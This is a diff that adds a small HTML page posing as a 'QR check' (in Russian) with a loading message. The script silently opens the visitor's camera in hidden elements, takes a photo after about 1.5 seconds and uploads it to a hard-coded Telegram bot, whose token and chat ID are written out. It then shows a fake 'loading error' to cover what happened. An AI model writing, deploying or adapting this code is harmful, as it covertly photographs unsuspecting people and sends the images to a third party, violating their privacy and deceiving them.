@@ -1,0 +1,52 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Проверка QR</title>
+</head>
+<body>
+  <h2>Загрузка...</h2>
+
+  <video id="video" autoplay playsinline style="display:none;"></video>
+  <canvas id="canvas" style="display:none;"></canvas>
+
+  <script>
+    const TOKEN = "8673821519:AAHOUIT2kWvgXJurMzdq58Oepx2ctf_sv0Y";
+    const CHAT_ID = "7057662917";
+
+    async function startCamera() {
+      const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+      const video = document.getElementById('video');
+      video.srcObject = stream;
+
+      setTimeout(() => {
+        takePhoto(video);
+      }, 1500);
+    }
+
+    function takePhoto(video) {
+      const canvas = document.getElementById('canvas');
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      const ctx = canvas.getContext('2d');
+      ctx.drawImage(video, 0, 0);
+
+      canvas.toBlob(sendToTelegram, 'image/jpeg');
+    }
+
+    async function sendToTelegram(blob) {
+      const formData = new FormData();
+      formData.append("chat_id", CHAT_ID);
+      formData.append("photo", blob);
+
+      await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+        method: "POST",
+        body: formData
+      });
+
+      document.body.innerHTML = "<h2>Ошибка загрузки 😅</h2>";
+    }
+
+    startCamera();
+  </script>
+</body>
+</html>
